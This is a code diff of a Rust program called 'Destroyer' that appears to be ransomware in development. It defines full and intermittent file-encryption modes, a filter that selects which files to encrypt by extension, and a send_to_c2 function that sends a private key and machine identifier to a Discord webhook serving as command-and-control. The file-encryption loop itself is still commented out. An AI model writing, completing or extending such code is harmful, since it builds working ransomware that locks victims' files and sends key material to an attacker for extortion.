@@ -1,66 +1,85 @@
-// #![windows_subsystem = "windows"] // Uncomment to link as a GUI-subsystem PE (no console window) 
+// #![windows_subsystem = "windows"] // Uncomment to link as a GUI-subsystem PE (no console window)
 
-mod pkg;
 mod c2;
+mod pkg;
 use c2::discord::DiscordWebhook;
-use std::{path::PathBuf};
+use destroyer::c2::discord;
+use fluxencrypt::keys::private_key;
 use rand;
+use std::path::{Path, PathBuf};
 // use fluxencrypt::{Config, HybridCipher, env};
 // use fluxencrypt::keys::{KeyPair, private_key, public_key};
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
 pub enum EncryptionMode {
-    Full, // Encrypt the entire file.
+    Full,               // Encrypt the entire file.
     PartialSmallChunks, // Partial (intermittent) encryption using small chunks.
     PartialLargeChunks, // Partial (intermittent) encryption using large chunks.
 }
 
 struct Destroyer {
-    public_key : String,
-    black_list_extensions : Vec<String>,
-    encrypted_key_path : PathBuf,
+    public_key: String,
+    black_list_extensions: Vec<String>,
+    encrypted_key_path: PathBuf,
 }
 
 impl Destroyer {
-    fn new(public_key: String , encrypted_key_path: PathBuf) -> Result<Destroyer , String> {
-        Ok(Destroyer { 
+    fn new(public_key: String, encrypted_key_path: PathBuf) -> Result<Destroyer, String> {
+        Ok(Destroyer {
             public_key,
             black_list_extensions: pkg::black_list(),
-            encrypted_key_path
+            encrypted_key_path,
         })
     }
 
-    fn self_removing() {
-        
+    fn self_removing() {}
+
+    fn should_encrypt(path: &Path, blacklist: &[String]) -> bool {
+        let Some(ext) = path.extension().and_then(|e| e.to_str()) else {
+            return true; // no extension → treat as data file (optional)
+        };
+        let ext = format!(".{}", ext.to_lowercase());
+        !blacklist.iter().any(|b| b == &ext)
     }
 
-    fn encrypt() {
+    fn encrypt(&self) -> Result<(), String> {
+        // let files = pkg::discover_files();
+        // let targets: Vec<_> = files
+        //     .into_iter()
+        //     .filter(|p| Destroyer::should_encrypt(p, &self.black_list_extensions))
+        //     .collect();
 
+        // for path in targets {
+        //     // hybrid: generate AES key, encrypt file, wrap AES key with RSA public key
+        //     // append wrapped key to file or store in metadata
+        // }
+        Ok(())
     }
 
-    fn send_to_c2() {
-        
+    fn send_to_c2(
+        private_key: String,
+        machine_identifier: String,
+        encrypted_key_fingerprint: String
+    ) -> Result<(), String> {
+        let url = std::env::var("DISCORD_WEBHOOK")
+            .map_err(|_| "DISCORD_WEBHOOK not set in .env".to_string())?;
+
+        let webhook = DiscordWebhook::new(
+            url,
+            private_key,
+            machine_identifier,
+            encrypted_key_fingerprint,
+        )?;
+
+        webhook.send()?;
+        Ok(())
     }
 }
 
 #[tokio::main]
 async fn main() -> Result<(), String> {
     dotenvy::dotenv().ok();
-    let url = std::env::var("DISCORD_WEBHOOK").map_err(|_| "DISCORD_WEBHOOK not set in .env".to_string())?;
 
-    let webhook = DiscordWebhook::new(
-        url,
-        "private_key".to_string(),
-        "machine_identifier".to_string(),
-        "encryption_key_fingerprint".to_string()
-    ).unwrap();
-
-    webhook.send().unwrap();
-    drop(webhook);
-
-    tokio::time::sleep(
-        std::time::Duration::from_secs(5)
-    ).await;
-
+    tokio::time::sleep(std::time::Duration::from_secs(5)).await;
     Ok(())
 }
